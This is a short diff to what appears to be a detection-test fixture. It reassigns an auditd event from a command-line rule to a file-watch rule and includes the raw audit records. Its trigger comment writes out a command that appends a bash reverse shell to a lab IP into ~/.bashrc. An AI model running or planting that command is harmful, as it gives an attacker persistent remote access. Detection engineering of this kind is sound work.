@@ -1,5 +1,5 @@
-# trigger: echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc — rule: lnx_shell_rc_append.yml
-# note: the auditd persist_shell_rc watch on the same file fires in parallel — layered coverage
+# trigger: echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc — rule: lnx_auditd_shell_rc_write.yml
+# note: this is the persist_shell_rc file-watch event. Typed at a prompt, echo is a bash builtin, so there is no execve here for lnx_shell_rc_append.yml to match
 type=SYSCALL msg=audit(1796086933.902:694): arch=c000003e syscall=257 success=yes exit=4 a0=ffffff9c a1=7f3b9c20da10 a2=441 a3=1a4 items=1 ppid=3310 pid=3321 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts1 ses=8 comm="bash" exe="/usr/bin/bash" subj=unconfined key="persist_shell_rc"
 type=PATH msg=audit(1796086933.902:694): item=0 name="/home/lab/.bashrc" inode=144150 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
 type=PROCTITLE msg=audit(1796086933.902:694): proctitle=62617368
